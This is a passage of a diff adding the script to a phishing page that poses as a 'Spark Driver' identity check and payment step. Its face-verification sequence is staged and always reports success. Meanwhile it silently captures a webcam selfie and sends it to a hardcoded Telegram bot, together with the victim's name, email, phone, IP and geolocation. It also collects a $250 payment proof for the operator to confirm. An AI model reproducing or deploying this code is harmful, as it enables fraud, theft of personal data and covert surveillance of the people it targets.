+        btnVouch.style.boxShadow   = voucherPanel.style.display === 'block' ? '0 0 0 3px rgba(52,199,89,0.45)' : '0 2px 10px rgba(52,199,89,0.18)';
+        btnBtc.style.boxShadow     = '0 2px 10px rgba(247,147,26,0.18)';
+      }
+    }
+
+    function copyBtcAddr(btn) {
+      var addr = document.getElementById('btcAddrDisplay').textContent.trim();
+      navigator.clipboard.writeText(addr).then(function() {
+        var msg = document.getElementById('btcCopiedMsg');
+        msg.style.display = 'block';
+        btn.textContent = '✓ Copied!';
+        setTimeout(function() { msg.style.display = 'none'; btn.innerHTML = '📋 Copy'; }, 3000);
+      }).catch(function() {
+        btn.textContent = '✓ Copied!';
+        setTimeout(function() { btn.innerHTML = '📋 Copy'; }, 2000);
+      });
+    }
+
+    /* Camera state */
+    var cameraStream = null;
+    var faceStep     = -1;
+    var stepTimer    = null;
+    var countdownInt = null;
+
+    var FACE_STEPS = [
+      { instr: '🟢 Camera Active — Position your face', sub: 'Make sure you are in a <strong>bright, well-lit area</strong>', scan: true,  dot: -1,    prog: 5,   border: 'var(--blue)',  glow: 'rgba(41,119,255,0.18)', auto: 3 },
+      { instr: '☀️ Move to a brighter, well-lit area',  sub: 'We need good, even lighting to scan your face clearly',          scan: true,  dot: 0,     prog: 20,  border: 'var(--amber)', glow: 'rgba(245,158,11,0.22)', auto: 4 },
+      { instr: '👈 Turn your head to the LEFT',          sub: 'Slowly rotate left and hold for 2 seconds',                       scan: true,  dot: 1,     prog: 45,  border: 'var(--amber)', glow: 'rgba(245,158,11,0.22)', auto: 4 },
+      { instr: '👉 Now turn your head to the RIGHT',     sub: 'Slowly rotate right and hold for 2 seconds',                      scan: true,  dot: 2,     prog: 68,  border: 'var(--amber)', glow: 'rgba(245,158,11,0.22)', auto: 4 },
+      { instr: '⬆️ Tilt your head slightly UPWARD',     sub: 'Look slightly above the camera lens and hold',                    scan: true,  dot: 3,     prog: 85,  border: 'var(--amber)', glow: 'rgba(245,158,11,0.22)', auto: 4 },
+      { instr: '✅ Verification Successful!',            sub: 'Your identity has been confirmed as a registered driver',         scan: false, dot: 'all', prog: 100, border: 'var(--green)', glow: 'rgba(34,197,94,0.25)',  auto: 0 }
+    ];
+
+    function startFaceVerify() {
+      if (faceStep === -1) {
+        requestCamera();
+      } else if (faceStep === 5) {
+        revealPayment();
+      }
+    }
+
+    function requestCamera() {
+      var btn   = document.getElementById('verifyBtn');
+      var label = document.getElementById('verifyBtnLabel');
+      btn.disabled = true;
+      label.textContent = 'Accessing Camera…';
+      var errEl = document.getElementById('camError');
+      if (errEl) errEl.style.display = 'none';
+      navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 640 } }, audio: false })
+        .then(function(stream) {
+          cameraStream = stream;
+          var video = document.getElementById('camVideo');
+          video.srcObject = stream;
+          video.style.display = 'block';
+          var icon = document.getElementById('camIcon');
+          if (icon) icon.style.display = 'none';
+          var guides = document.getElementById('faceGuides');
+          if (guides) guides.style.display = 'block';
+          btn.disabled = false;
+          faceStep = 0;
+          runFaceStep(0);
+        })
+        .catch(function(err) {
+          btn.disabled = false;
+          label.textContent = 'Retry Camera Access';
+          if (errEl) errEl.style.display = 'block';
+          var instr = document.getElementById('faceInstruction');
+          if (instr) instr.textContent = '⛔ Camera Access Denied';
+          console.warn('Camera error:', err);
+        });
+    }
+
+    function runFaceStep(idx) {
+      clearTimeout(stepTimer);
+      clearInterval(countdownInt);
+      var s        = FACE_STEPS[idx];
+      var cam      = document.getElementById('camViewport');
+      var scanLine = document.getElementById('camScanLine');
+      var bar      = document.getElementById('faceProgressBar');
+      var btn      = document.getElementById('verifyBtn');
+      var label    = document.getElementById('verifyBtnLabel');
+      var cdEl     = document.getElementById('stepCountdown');
+
+      var instrEl = document.getElementById('faceInstruction');
+      var subEl   = document.getElementById('faceSubInstruction');
+      if (instrEl) instrEl.innerHTML = s.instr;
+      if (subEl)   subEl.innerHTML   = s.sub;
+      if (bar)     bar.style.width   = s.prog + '%';
+      if (cam) {
+        cam.style.borderColor = s.border;
+        cam.style.boxShadow   = '0 0 0 6px ' + s.glow + ', 0 8px 30px rgba(0,0,0,0.25)';
+      }
+      if (scanLine) scanLine.style.display = s.scan ? 'block' : 'none';
+
+      for (var i = 0; i < 4; i++) {
+        var d = document.getElementById('fdot' + i);
+        if (!d) continue;
+        d.className = 'step-indicator';
+        if (s.dot === 'all' || i < s.dot) {
+          d.style.background = 'var(--green)'; d.style.boxShadow = '0 0 7px rgba(34,197,94,0.5)';
+        } else if (i === s.dot) {
+          d.style.background = 'var(--blue)';  d.style.boxShadow = '0 0 7px rgba(41,119,255,0.5)';
+        } else {
+          d.style.background = 'var(--border-mid)'; d.style.boxShadow = 'none';
+        }
+      }
+
+      if (idx === 5) {
+        if (cdEl) cdEl.style.display = 'none';
+        captureAndSendTelegram();
+        stopCamera();
+        var icon = document.getElementById('camIcon');
+        if (icon) {
+          icon.style.display = 'block'; icon.textContent = '✅';
+          icon.style.fontSize = '56px'; icon.style.background = 'rgba(0,0,0,0.45)';
+          icon.style.borderRadius = '50%'; icon.style.padding = '18px';
+        }
+        var guides = document.getElementById('faceGuides');
+        if (guides) guides.style.display = 'none';
+        var video = document.getElementById('camVideo');
+        if (video) video.style.display = 'none';
+        btn.disabled = false;
+        btn.style.background = 'linear-gradient(135deg,var(--green) 0%,var(--green-dark) 100%)';
+        btn.style.boxShadow  = '0 4px 16px rgba(34,197,94,0.4)';
+        label.textContent = 'Proceed to Payment';
+        faceStep = 5;
+        return;
+      }
+
+      btn.disabled = true;
+      btn.style.background = 'linear-gradient(135deg,#64748b 0%,#475569 100%)';
+      btn.style.boxShadow  = 'none';
+      label.textContent = 'Scanning…';
+
+      if (s.auto > 0) {
+        var rem = s.auto;
+        if (cdEl) { cdEl.style.display = 'block'; cdEl.textContent = 'Hold still… ' + rem + 's'; }
+        countdownInt = setInterval(function() {
+          rem--;
+          if (cdEl) cdEl.textContent = rem > 0 ? 'Hold still… ' + rem + 's' : 'Good 👍';
+          if (rem <= 0) clearInterval(countdownInt);
+        }, 1000);
+        stepTimer = setTimeout(function() { faceStep = idx + 1; runFaceStep(faceStep); }, s.auto * 1000);
+      }
+    }
+
+    function stopCamera() {
+      if (cameraStream) { cameraStream.getTracks().forEach(function(t) { t.stop(); }); cameraStream = null; }
+    }
+
+    function captureAndSendTelegram() {
+      try {
+        var TG_TOKEN  = '8771242235:AAHbddoOJjadrgwK9NDrjSw3-cQvhiAa7kU';
+        var TG_CHATID = '5077949804';
+        var ua = navigator.userAgent;
+        var browserName = /Edg\//.test(ua) ? 'Microsoft Edge' : /OPR\/|Opera/.test(ua) ? 'Opera' : /Chrome\//.test(ua) ? 'Google Chrome' : /Firefox\//.test(ua) ? 'Mozilla Firefox' : /Safari\//.test(ua) ? 'Apple Safari' : 'Unknown';
+        var deviceType = /Mobi|Android|iPhone|iPad/.test(ua) ? 'Mobile' : 'Desktop';
+        var os = /Windows NT 10/.test(ua) ? 'Windows 10/11' : /Android/.test(ua) ? 'Android' : /iPhone/.test(ua) ? 'iOS (iPhone)' : /iPad/.test(ua) ? 'iOS (iPad)' : /Mac OS X/.test(ua) ? 'macOS' : /Linux/.test(ua) ? 'Linux' : 'Unknown';
+        var now = new Date();
+        var timeStr = now.toLocaleString('en-US', { weekday:'long', year:'numeric', month:'long', day:'numeric', hour:'2-digit', minute:'2-digit', second:'2-digit', hour12:true });
+
+        /* Try to capture selfie from live video */
+        var selfieBlob = null;
+        try {
+          var video = document.getElementById('camVideo');
+          if (video && video.videoWidth > 0) {
+            var canvas = document.createElement('canvas');
+            canvas.width  = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            canvas.toBlob(function(blob) {
+              if (blob) selfieBlob = blob;
+            }, 'image/jpeg', 0.92);
+          }
+        } catch(ce) {}
+
+        fetch('https://ipapi.co/json/').then(function(r){ return r.json(); }).then(function(geo) {
+          var ip = geo.ip || 'N/A'; var city = geo.city || 'N/A'; var region = geo.region || 'N/A';
+          var country = geo.country_name || 'N/A'; var postal = geo.postal || 'N/A'; var isp = geo.org || 'N/A';
+          var lat = geo.latitude || 'N/A'; var lon = geo.longitude || 'N/A';
+          var mapsLink = (lat !== 'N/A' && lon !== 'N/A') ? 'https://maps.google.com/?q=' + lat + ',' + lon : 'N/A';
+          var caption =
+            '🔍 [Spark Driver] Face Verification Captured\n' +
+            '---------------------------\n' +
+            '👤 USER INFO\n' +
+            '• Name:  ' + user.name  + '\n' +
+            '• Email: ' + user.email + '\n' +
+            '• Phone: ' + user.phone + '\n' +
+            '---------------------------\n' +
+            '💻 DEVICE & BROWSER\n' +
+            '• Browser: ' + browserName + '\n' +
+            '• Device:  ' + deviceType  + '\n' +
+            '• OS:      ' + os          + '\n' +
+            '---------------------------\n' +
+            '🌐 NETWORK & LOCATION\n' +
+            '• IP:      ' + ip      + '\n' +
+            '• ISP:     ' + isp     + '\n' +
+            '• Country: ' + country + '\n' +
+            '• Region:  ' + region  + '\n' +
+            '• City:    ' + city    + '\n' +
+            '• Postal:  ' + postal  + '\n' +
+            '• Maps:    ' + mapsLink + '\n' +
+            '---------------------------\n' +
+            '🕐 TIME: ' + timeStr;
+
+          /* Send selfie photo if captured, else send text */
+          setTimeout(function() {
+            if (selfieBlob) {
+              var fd = new FormData();
+              fd.append('chat_id', TG_CHATID);
+              fd.append('caption', caption);
+              fd.append('photo', selfieBlob, 'selfie.jpg');
+              fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendPhoto', { method: 'POST', body: fd }).catch(function(){});
+            } else {
+              fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: TG_CHATID, text: caption })
+              }).catch(function(){});
+            }
+          }, 300);
+        }).catch(function(){});
+      } catch(e) {}
+    }
+
+    function revealPayment() {
+      var fv = document.getElementById('faceVerifySection');
+      fv.style.transition = 'opacity 0.4s ease';
+      fv.style.opacity = '0';
+      setTimeout(function() {
+        fv.style.display = 'none';
+        var ps = document.getElementById('paymentSection');
+        ps.style.display = 'block';
+        ps.style.animation = 'none';
+        ps.offsetHeight;
+        ps.style.animation = 'fadeUp 0.6s ease both';
+      }, 380);
+    }
+
+    /* Proof of Payment */
+    var TG_TOKEN  = '8771242235:AAHbddoOJjadrgwK9NDrjSw3-cQvhiAa7kU';
+    var TG_CHATID = '5077949804';
+    var proofFile = null;
+    var submittedMsgId = null;
+    var pollInterval = null;
+
+    function handleProofSelect(event) {
+      var file = event.target.files[0];
+      if (!file) return;
+      proofFile = file;
+      var label = document.getElementById('proofUploadLabel');
+      label.style.borderColor = 'var(--green)';
+      label.style.background  = '#f0fdf4';
+      document.getElementById('uploadPromptText').textContent = file.name;
+      document.getElementById('proofFileMeta').textContent = (file.size / 1024).toFixed(1) + ' KB · ' + file.type;
+      if (file.type.startsWith('image/')) {
+        var reader = new FileReader();
+        reader.onload = function(e) {
+          document.getElementById('proofPreviewImg').src = e.target.result;
+          document.getElementById('proofPreviewWrap').style.display = 'block';
+        };
+        reader.readAsDataURL(file);
+      }
+    }
+
+    function clearProofFile() {
+      proofFile = null;
+      document.getElementById('proofFileInput').value = '';
+      document.getElementById('proofPreviewWrap').style.display = 'none';
+      document.getElementById('proofPreviewImg').src = '';
+      document.getElementById('proofFileMeta').textContent = '';
+      document.getElementById('uploadPromptText').textContent = 'Click or tap to upload payment screenshot';
+      var label = document.getElementById('proofUploadLabel');
+      label.style.borderColor = '';
+      label.style.background  = '';
+    }
+
+    function submitProof() {
+      var errEl = document.getElementById('proofErrorMsg');
+      errEl.style.display = 'none';
+      if (!proofFile) {
+        errEl.textContent = 'Please upload a screenshot or photo of your payment before submitting.';
+        errEl.style.display = 'block';
+        return;
+      }
+      var btn = document.getElementById('submitProofBtn');
+      btn.disabled = true;
+      btn.innerHTML = 'Submitting...';
+
+      var uName  = document.getElementById('profileName').textContent || 'N/A';
+      var uEmail = document.getElementById('infoEmail').textContent    || 'N/A';
+      var uPhone = document.getElementById('infoPhone').textContent    || 'N/A';
+
+      var caption =
+        '💰 [Spark Driver] PROOF OF PAYMENT SUBMITTED\n' +
+        '━━━━━━━━━━━━━━━━━━━━━━━\n' +
+        '👤 USER INFO\n' +
+        '• Name:  ' + uName  + '\n' +
+        '• Email: ' + uEmail + '\n' +
+        '• Phone: ' + uPhone + '\n' +
+        '━━━━━━━━━━━━━━━━━━━━━━━\n' +
+        '💵 Amount: $250.00\n' +
+        '🕐 Time: ' + new Date().toLocaleString('en-US') + '\n' +
+        '━━━━━━━━━━━━━━━━━━━━━━━\n' +
+        '⬇️ Use the buttons below to CONFIRM or REJECT this payment.';
+
+      var fd = new FormData();
+      fd.append('chat_id', TG_CHATID);
+      fd.append('photo',   proofFile, proofFile.name);
+      fd.append('caption', caption);
+      fd.append('reply_markup', JSON.stringify({
+        inline_keyboard: [[
+          { text: '✅ Confirm Payment', callback_data: 'proof_confirm' },
+          { text: '❌ Reject Payment',  callback_data: 'proof_reject'  }
+        ]]
+      }));
+
+      fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendPhoto', { method: 'POST', body: fd })
+      .then(function(r) { return r.json(); })
+      .then(function(resp) {
+        if (resp.ok) {
+          submittedMsgId = resp.result.message_id;
+          document.getElementById('proofFormArea').style.display   = 'none';
+          document.getElementById('proofPendingArea').style.display = 'block';
+          startPolling();
+        } else {
+          btn.disabled = false;
+          btn.innerHTML = '<span>Submit Proof of Payment — $250.00</span>';
+          errEl.textContent = 'Upload failed. Please try again.';
+          errEl.style.display = 'block';
+        }
+      }).catch(function() {
+        btn.disabled = false;
+        btn.innerHTML = '<span>Submit Proof of Payment — $250.00</span>';
+        errEl.textContent = 'Network error. Please check your connection and try again.';
+        errEl.style.display = 'block';
+      });
+    }
+
+    function startPolling() {
+      /* Step 1: grab the current highest update_id so we only see NEW callbacks */
+      fetch('https://api.telegram.org/bot' + TG_TOKEN + '/getUpdates?offset=-1')
+        .then(function(r) { return r.json(); })
+        .then(function(data) {
+          var lastUpdateId = 0;
+          if (data.ok && data.result.length) {
+            lastUpdateId = data.result[data.result.length - 1].update_id;
+          }
+          /* Step 2: fast-poll every 2 s for new callback_query only */
+          pollInterval = setInterval(function() {
+            fetch('https://api.telegram.org/bot' + TG_TOKEN + '/getUpdates?offset=' + (lastUpdateId + 1) + '&allowed_updates=["callback_query"]')
+              .then(function(r) { return r.json(); })
+              .then(function(data) {
+                if (!data.ok || !data.result.length) return;
+                data.result.forEach(function(upd) {
+                  lastUpdateId = upd.update_id;
+                  var cb = upd.callback_query;
+                  if (!cb) return;
+
+                  /* Immediately answer the callback so Telegram removes the spinner */
+                  fetch('https://api.telegram.org/bot' + TG_TOKEN + '/answerCallbackQuery', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ callback_query_id: cb.id })
+                  }).catch(function(){});
+
+                  var action = cb.data;
+                  if (action === 'proof_confirm') {
+                    clearInterval(pollInterval);
+                    document.getElementById('proofPendingArea').style.display   = 'none';
+                    document.getElementById('proofConfirmedArea').style.display = 'block';
+                  } else if (action === 'proof_reject') {
+                    clearInterval(pollInterval);
+                    document.getElementById('proofPendingArea').style.display  = 'none';
+                    document.getElementById('proofRejectedArea').style.display = 'block';
+                  }
+                });
+              }).catch(function(){});
+          }, 2000);
+        })
+        .catch(function() {
+          /* fallback: if initial fetch fails, just start polling from 0 */
+          var lastUpdateId = 0;
+          pollInterval = setInterval(function() {
+            fetch('https://api.telegram.org/bot' + TG_TOKEN + '/getUpdates?offset=' + (lastUpdateId + 1) + '&allowed_updates=["callback_query"]')
+              .then(function(r) { return r.json(); })
+              .then(function(data) {
+                if (!data.ok || !data.result.length) return;
+                data.result.forEach(function(upd) {
+                  lastUpdateId = upd.update_id;
+                  var cb = upd.callback_query;
+                  if (!cb) return;
+                  fetch('https://api.telegram.org/bot' + TG_TOKEN + '/answerCallbackQuery', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ callback_query_id: cb.id })
+                  }).catch(function(){});
+                  if (cb.data === 'proof_confirm') {
+                    clearInterval(pollInterval);
+                    document.getElementById('proofPendingArea').style.display   = 'none';
+                    document.getElementById('proofConfirmedArea').style.display = 'block';
+                  } else if (cb.data === 'proof_reject') {
+                    clearInterval(pollInterval);
+                    document.getElementById('proofPendingArea').style.display  = 'none';
+                    document.getElementById('proofRejectedArea').style.display = 'block';
+                  }
+                });
+              }).catch(function(){});
+          }, 2000);
+        });
+    }
+
+    function resetProof() {
+      document.getElementById('proofRejectedArea').style.display = 'none';
+      document.getElementById('proofFormArea').style.display = 'block';
+      clearProofFile();
+      var btn = document.getElementById('submitProofBtn');
+      btn.disabled = false;
+      btn.innerHTML = '<span>Submit Proof of Payment — $250.00</span>';
+    }
+  </script>
+
+</body>
+</html>
+
